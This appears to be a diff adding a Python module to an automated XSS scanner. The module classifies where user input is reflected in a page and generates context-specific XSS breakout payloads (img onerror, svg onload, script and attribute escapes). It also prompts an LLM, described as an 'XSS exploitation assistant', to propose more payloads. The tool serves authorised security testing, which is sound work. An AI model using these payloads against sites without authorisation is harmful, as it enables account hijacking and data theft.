@@ -1,0 +1,117 @@
+"""LLM-assisted XSS payload escalation — the "suspected -> confirmed" ceiling raiser.
+
+The deterministic probes leave many *suspected* signals: a marker was reflected but our
+fixed payload set did not execute (because the reflection lands in a context our defaults
+don't break out of — a JS string, a quoted attribute, an HTML comment). This module escalates
+exactly those stuck cases: it classifies *where* the input is reflected and produces context-
+tailored payloads that still carry the caller's execution marker.
+
+Design contract (keeps recall floor deterministic, only raises the ceiling):
+- The LLM only *proposes* payloads; the browser probe still *confirms* execution via the
+  unique window marker, so false positives cannot be introduced.
+- Every returned payload must contain the exact ``marker_expr`` (the JS that sets the marker);
+  proposals that don't are dropped. If no LLM is configured or it errors, a deterministic
+  per-context template set is used, so the loop works with or without a model.
+"""
+
+from __future__ import annotations
+
+from typing import Any
+
+
+def classify_reflection_context(body: str, marker: str) -> str:
+    """Classify the syntactic context in which ``marker`` appears in ``body``.
+
+    Returns one of: ``js_double_string``, ``js_single_string``, ``js_code``, ``html_comment``,
+    ``attribute_double``, ``attribute_single``, ``tag``, ``html_text``, ``unknown``.
+    """
+    body = body or ""
+    idx = body.find(marker)
+    if idx < 0:
+        return "unknown"
+    before = body[:idx]
+
+    if before.rfind("<script") > before.rfind("</script"):
+        segment = before[before.rfind("<script"):]
+        if segment.count('"') % 2 == 1:
+            return "js_double_string"
+        if segment.count("'") % 2 == 1:
+            return "js_single_string"
+        return "js_code"
+
+    if before.rfind("<!--") > before.rfind("-->"):
+        return "html_comment"
+
+    if before.rfind("<") > before.rfind(">"):  # inside an open tag
+        segment = before[before.rfind("<"):]
+        if segment.count('"') % 2 == 1:
+            return "attribute_double"
+        if segment.count("'") % 2 == 1:
+            return "attribute_single"
+        return "tag"
+
+    return "html_text"
+
+
+def _heuristic_payloads(context: str, marker_expr: str) -> list[str]:
+    img = f'<img src=x onerror="{marker_expr}">'
+    svg = f'<svg onload="{marker_expr}">'
+    table = {
+        "js_double_string": [f'";{marker_expr};//', f"</script>{img}", f'"-{marker_expr}-"'],
+        "js_single_string": [f"';{marker_expr};//", f"</script>{img}", f"'-{marker_expr}-'"],
+        "js_code": [f";{marker_expr};", f"</script>{img}"],
+        "html_comment": [f"--><img src=x onerror=\"{marker_expr}\">"],
+        "attribute_double": [f'"><img src=x onerror="{marker_expr}">', f'" onmouseover="{marker_expr}" x="'],
+        "attribute_single": [f"'><img src=x onerror=\"{marker_expr}\">", f"' onmouseover='{marker_expr}' x='"],
+        "tag": [f"><img src=x onerror=\"{marker_expr}\">", svg],
+    }
+    return table.get(context, [img, svg, f"<img src=x onerror='{marker_expr}'>"])
+
+
+def _llm_payloads(context: str, marker_expr: str, llm: Any, max_payloads: int) -> list[str]:
+    system = (
+        "You are an XSS exploitation assistant in an authorized security test. Given the "
+        "syntactic context where user input is reflected, return payloads that break out of "
+        "that context and execute JavaScript. Respond ONLY as JSON: {\"payloads\": [\"...\"]}."
+    )
+    user = (
+        f"Reflection context: {context}\n"
+        f"The JavaScript that must run on success is exactly: {marker_expr}\n"
+        f"Every payload MUST embed that exact JavaScript so execution is detectable. "
+        f"Return up to {max_payloads} diverse payloads for this context."
+    )
+    result = llm.generate_json(system, user)
+    raw = result.get("payloads") if isinstance(result, dict) else None
+    if not isinstance(raw, list):
+        return []
+    # Only keep payloads that actually carry our detectable marker expression.
+    return [str(p) for p in raw if isinstance(p, (str,)) and marker_expr in str(p)]
+
+
+def escalate_xss_payloads(
+    context: str,
+    marker_expr: str,
+    *,
+    llm: Any | None = None,
+    max_payloads: int = 6,
+) -> list[str]:
+    """Return context-tailored XSS payloads (LLM-first, deterministic fallback).
+
+    Each payload embeds ``marker_expr`` so a downstream browser probe confirms execution
+    deterministically. LLM proposals are validated (must contain ``marker_expr``); on any
+    failure or empty result the heuristic template set is used.
+    """
+    payloads: list[str] = []
+    if llm is not None:
+        try:
+            payloads = _llm_payloads(context, marker_expr, llm, max_payloads)
+        except Exception:
+            payloads = []
+    if not payloads:
+        payloads = _heuristic_payloads(context, marker_expr)
+
+    deduped: list[str] = []
+    for payload in payloads:
+        if payload and payload not in deduped:
+            deduped.append(payload)
+    return deduped[:max_payloads]
